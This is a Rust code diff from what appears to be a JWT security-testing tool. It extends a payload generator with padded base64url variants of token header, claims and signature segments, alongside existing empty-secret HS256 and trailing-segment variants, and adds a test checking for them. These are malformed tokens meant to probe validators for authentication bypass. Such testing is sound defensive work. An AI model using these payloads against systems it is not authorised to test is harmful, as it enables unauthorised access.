@@ -1226,6 +1226,24 @@ pub fn generate_header_quirks_payload(token: &str) -> Result<Vec<String>> {
         // HS256-signed with empty secret.
         let signing = format!("{header_b64}.{claims_part}");
         payloads.push(sign_hs256(&signing, b""));
+
+        // Some decoders accept padded base64url segments even though compact
+        // JWS requires the unpadded representation.
+        let padded_header = general_purpose::URL_SAFE.encode(raw);
+        payloads.push(format!("{padded_header}.{claims_part}.{original_sig}"));
+    }
+
+    if let Ok(claims_bytes) = general_purpose::URL_SAFE_NO_PAD.decode(claims_part) {
+        let padded_claims = general_purpose::URL_SAFE.encode(claims_bytes);
+        payloads.push(format!("{original_header}.{padded_claims}.{original_sig}"));
+    }
+    if !original_sig.is_empty() {
+        if let Ok(signature_bytes) = general_purpose::URL_SAFE_NO_PAD.decode(original_sig) {
+            let padded_signature = general_purpose::URL_SAFE.encode(signature_bytes);
+            payloads.push(format!(
+                "{original_header}.{claims_part}.{padded_signature}"
+            ));
+        }
     }
 
     // 4th-segment trailing garbage on the original token.
@@ -3009,6 +3027,12 @@ mod tests {
 
         // At least one variant has a 4th segment.
         assert!(payloads.iter().any(|p| p.split('.').count() == 4));
+        assert!(
+            payloads
+                .iter()
+                .any(|p| p.split('.').any(|segment| segment.ends_with('='))),
+            "expected padded base64url segment variants"
+        );
     }
 
     #[test]
